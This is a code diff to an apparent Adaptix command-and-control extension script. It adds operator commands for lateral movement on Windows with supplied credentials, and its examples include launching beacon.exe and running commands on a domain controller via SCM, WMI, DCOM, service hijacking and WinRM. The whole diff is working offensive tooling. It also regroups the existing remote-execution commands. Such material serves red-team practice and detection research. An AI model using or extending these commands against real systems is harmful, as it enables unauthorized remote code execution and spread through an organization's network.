@@ -2084,6 +2084,67 @@ cmd_tokenvault.setPreHook(function (id, cmdline, parsed_json) {
 });
 
 /* ------------------------------------------------------------------ */
+/* Explicit-credential lateral execution                               */
+/* ------------------------------------------------------------------ */
+
+var cmd_smbexecas = ax.create_command("bof-smbexecas", "Run a command with supplied credentials (local run-as or remote SCM)", "bof-smbexecas bob password123 C:\\Windows\\Temp\\beacon.exe");
+cmd_smbexecas.addArgString("username", true, "Account name (DOMAIN\\user or user@domain also works)");
+cmd_smbexecas.addArgString("password", true, "Account password");
+cmd_smbexecas.addArgString("command", true, "Command line to run");
+cmd_smbexecas.addArgString("target", "Remote host (empty = run locally as the user)", "");
+cmd_smbexecas.addArgString("domain", "Domain (empty = parse from username or local)", "");
+cmd_smbexecas.addArgString("service", "Service name for remote execution", "bofsmbexecas");
+cmd_smbexecas.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr", [parsed_json["username"], parsed_json["password"], parsed_json["command"], parsed_json["target"], parsed_json["domain"], parsed_json["service"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "smbexecas")}" ${params}`, "BOF: smbexecas");
+});
+
+var cmd_wmiexecas = ax.create_command("bof-wmiexecas", "Run a command with supplied credentials (local run-as or remote WMI)", "bof-wmiexecas bob password123 \"cmd.exe /c whoami\" DC01");
+cmd_wmiexecas.addArgString("username", true, "Account name (DOMAIN\\user or user@domain also works)");
+cmd_wmiexecas.addArgString("password", true, "Account password");
+cmd_wmiexecas.addArgString("command", true, "Command line to run");
+cmd_wmiexecas.addArgString("target", "Remote host (empty = run locally as the user)", "");
+cmd_wmiexecas.addArgString("domain", "Domain (empty = parse from username or local)", "");
+cmd_wmiexecas.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr", [parsed_json["username"], parsed_json["password"], parsed_json["command"], parsed_json["target"], parsed_json["domain"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wmiexecas")}" ${params}`, "BOF: wmiexecas");
+});
+
+var cmd_dcomexecas = ax.create_command("bof-dcomexecas", "Run a command with supplied credentials (local run-as or remote DCOM)", "bof-dcomexecas bob password123 cmd.exe \"/c whoami\" DC01");
+cmd_dcomexecas.addArgString("username", true, "Account name (DOMAIN\\user or user@domain also works)");
+cmd_dcomexecas.addArgString("password", true, "Account password");
+cmd_dcomexecas.addArgString("command", true, "Executable to launch");
+cmd_dcomexecas.addArgString("arguments", "Arguments for the executable", "");
+cmd_dcomexecas.addArgString("target", "Remote host (empty = run locally as the user)", "");
+cmd_dcomexecas.addArgString("domain", "Domain (empty = parse from username or local)", "");
+cmd_dcomexecas.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr", [parsed_json["username"], parsed_json["password"], parsed_json["command"], parsed_json["arguments"], parsed_json["target"], parsed_json["domain"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "dcomexecas")}" ${params}`, "BOF: dcomexecas");
+});
+
+var cmd_scshellas = ax.create_command("bof-scshellas", "Reconfigure a remote service with supplied credentials", "bof-scshellas bob password123 Browser \"cmd.exe /c whoami\" DC01");
+cmd_scshellas.addArgString("username", true, "Account name (DOMAIN\\user or user@domain also works)");
+cmd_scshellas.addArgString("password", true, "Account password");
+cmd_scshellas.addArgString("service", true, "Existing service to reconfigure");
+cmd_scshellas.addArgString("command", true, "Command line to run");
+cmd_scshellas.addArgString("target", true, "Remote host");
+cmd_scshellas.addArgString("domain", "Domain (empty = parse from username or local)", "");
+cmd_scshellas.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr,cstr", [parsed_json["username"], parsed_json["password"], parsed_json["service"], parsed_json["command"], parsed_json["target"], parsed_json["domain"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "scshellas")}" ${params}`, "BOF: scshellas");
+});
+
+var cmd_winrm_execas = ax.create_command("bof-winrm-execas", "Run a command over WS-Man with supplied credentials", "bof-winrm-execas bob password123 DC01 \"whoami\"");
+cmd_winrm_execas.addArgString("username", true, "Account name");
+cmd_winrm_execas.addArgString("password", true, "Account password");
+cmd_winrm_execas.addArgString("host", true, "Hostname, host:port or WS-Man URL");
+cmd_winrm_execas.addArgString("command", true, "Command to run");
+cmd_winrm_execas.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr", [parsed_json["host"], parsed_json["command"], parsed_json["username"], parsed_json["password"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "winrm-exec")}" ${params}`, "BOF: winrm-execas");
+});
+
+/* ------------------------------------------------------------------ */
 /* Registration                                                        */
 /* ------------------------------------------------------------------ */
 
@@ -2117,7 +2178,6 @@ var group_network = ax.create_commands_group("AdaptixBOFKit-Network", [
     cmd_netuse_list, cmd_nettime, cmd_netloggedon, cmd_netsession,
     cmd_listdns, cmd_probe, cmd_smbinfo, cmd_enumwebclient,
     cmd_portscanbof, cmd_netsession2, cmd_netuse_add, cmd_nbtscan,
-    cmd_wmiexec, cmd_scshell, cmd_winrm_exec,
     cmd_icmpscan, cmd_rpcmap, cmd_dfscoerce, cmd_porthunt,
     cmd_wpadcheck, cmd_dnscache, cmd_iptables, cmd_wifiprofiles,
     cmd_arpspoofcheck
@@ -2125,7 +2185,9 @@ var group_network = ax.create_commands_group("AdaptixBOFKit-Network", [
 ax.register_commands_group(group_network, ["beacon"], ["windows"], []);
 
 var group_lateral = ax.create_commands_group("AdaptixBOFKit-Lateral", [
-    cmd_smbexec, cmd_dcomexec, cmd_rdphijack
+    cmd_smbexec, cmd_wmiexec, cmd_dcomexec, cmd_scshell, cmd_winrm_exec,
+    cmd_smbexecas, cmd_wmiexecas, cmd_dcomexecas, cmd_scshellas,
+    cmd_rdphijack, cmd_winrm_execas
 ]);
 ax.register_commands_group(group_lateral, ["beacon"], ["windows"], []);
 
